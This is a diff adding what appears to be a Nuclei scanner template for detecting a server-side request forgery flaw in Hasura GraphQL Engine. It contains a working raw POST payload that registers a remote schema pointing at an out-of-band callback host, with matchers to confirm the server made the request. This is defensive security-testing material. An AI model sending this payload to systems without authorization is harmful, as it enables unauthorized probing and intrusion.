@@ -1,0 +1,29 @@
+id: hasura-graphql-ssrf
+name: Hasura GraphQL Engine - Server Side Request Forgery
+author: princechaddha
+severity: high
+description: Hasura GraphQL Engine is vulnerable to SSRF( Server Side Request Forgery )
+tags:
+- hasura
+- ssrf
+- graphql
+- vuln
+- nuclei
+references:
+- https://cxsecurity.com/issue/WLB-2021040115
+info:
+  cwe-id: CWE-918
+  imported-from: nuclei
+requests:
+- raw:
+  - "POST /v1/query HTTP/1.1\nHost: {{Host}}\nContent-Type: application/json\nAccept: */*\n\n{\n   \"type\":\"bulk\",\n   \"args\":[\n      {\n         \"type\":\"add_remote_schema\",\n         \"args\":{\n            \"name\":\"test\",\n            \"definition\":{\n               \"url\":\"https://{{interactsh-url}}\",\n               \"headers\":[\n               ],\n               \"timeout_seconds\":60,\n               \"forward_client_headers\":true\n            }\n         }\n      }\n   ]\n}"
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 400
+  - type: word
+    part: interactsh_protocol
+    words:
+    - http
